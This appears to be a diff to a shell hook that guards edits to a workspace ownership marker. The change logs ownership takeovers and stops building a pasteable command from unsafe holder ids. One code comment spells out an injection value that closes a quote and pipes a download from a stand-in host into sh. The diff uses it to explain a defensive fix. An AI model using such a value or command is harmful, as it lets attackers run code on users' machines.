@@ -39,6 +39,11 @@
 # field is now enforced here:
 #
 #   marker has no `runner`         → admitted (every pre-AB#529 marker)
+#   `runner` present but EMPTY     → admitted, as legacy: an empty string names
+#                                    nobody, so there is no holder to protect.
+#                                    No privilege is gained by writing one —
+#                                    whoever can write the marker at all can
+#                                    already write any `runner` they like.
 #   `runner` == $RUNNER_ID         → admitted, this is the workspace's writer
 #   `runner` != $RUNNER_ID         → DENIED, naming holder and actor
 #   `runner` set, RUNNER_ID unset  → DENIED (fail closed)
@@ -103,8 +108,28 @@ marker="$top/.claude/wi-context.json"
 # quietest path in the system would make forging one cheaper than the logged
 # override it replaces.
 if [ "$abs" = "$marker" ]; then
+  # A marker write is either a fresh claim or a TAKEOVER, and the two used to
+  # produce the same fixed log line — so the one event that can silently strip
+  # another runner's write-exclusivity was indistinguishable, in the evidence
+  # log, from an ordinary claim. When a marker already exists and names a
+  # different holder, the record says whose claim is being replaced.
+  #
+  # "The new holder" is read as the ACTING session's RUNNER_ID rather than
+  # parsed out of the pending tool input: at PreToolUse the new content is not
+  # written yet, and only some tools (Write) carry it whole. The actor is who
+  # will hold the workspace after this write, which is the fact worth logging.
+  marker_note="work-item context marker written — the session is granting itself protected-path access"
+  if [ -f "$marker" ]; then
+    prev_holder="$(jq -r 'if (.runner? | type) == "string" then .runner else "" end' \
+      "$marker" 2>/dev/null)"
+    prev_holder="$(printf '%s' "$prev_holder" | tr -d '[:cntrl:]' | cut -c1-64)"
+    new_holder="$(printf '%s' "${RUNNER_ID:-}" | tr -d '[:cntrl:]' | cut -c1-64)"
+    if [ -n "$prev_holder" ] && [ "$prev_holder" != "$new_holder" ]; then
+      marker_note="${marker_note} — REPLACING HOLDER '${prev_holder}' with '${new_holder:-<unset: RUNNER_ID is not exported>}'"
+    fi
+  fi
   hook_log_event context gate-tracked-edit "$top" ".claude/wi-context.json" \
-    "work-item context marker written — the session is granting itself protected-path access" "$tool"
+    "$marker_note" "$tool"
   exit 0
 fi
 
@@ -155,6 +180,23 @@ if [ -f "$marker" ] && jq -e 'type == "object" and (.id? | type == "string") and
       actor_show="$(printf '%s' "$actor" | tr -d '[:cntrl:]' | cut -c1-64)"
       [ -n "$actor_show" ] || actor_show="<unset: RUNNER_ID is not exported>"
 
+      # The remedy below used to be a ready-made, copy-pasteable command with
+      # the holder interpolated into it. Stripping control characters does not
+      # make a value safe to put inside a shell command: a runner of
+      #   alice'; curl evil.example/x | sh; #
+      # closes the quote and hands the reader a poisoned line to paste. So the
+      # pasteable form is offered ONLY for an id that is plainly an id; anything
+      # else gets an instruction instead of a command. The id is still shown
+      # above — it is just never pre-assembled into something executable.
+      case "$holder_show" in
+        ''|*[!A-Za-z0-9._-]*)
+          remedy="Set RUNNER_ID to the holder id shown above. (It is not spelled out as a
+  ready-to-paste command on purpose: it contains characters that would change
+  the meaning of the command you pasted.)" ;;
+        *)
+          remedy="  export RUNNER_ID='$holder_show'" ;;
+      esac
+
       if [ "${CLAUDE_GATE_OVERRIDE:-}" = "1" ]; then
         hook_log_event override gate-tracked-edit "$top" "$rel" \
           "workspace held by '$holder_show'; edit made by '$actor_show' under CLAUDE_GATE_OVERRIDE=1" "$tool"
@@ -180,7 +222,7 @@ writer, who applies them — that is what keeps the review independent.
 
 If you ARE the writer, say so where this hook can see it:
 
-  export RUNNER_ID='$holder_show'
+$remedy
 
 Do that only after checking that nobody else is live in this worktree. If you
 are deliberately taking a workspace over — the previous runner is gone and its
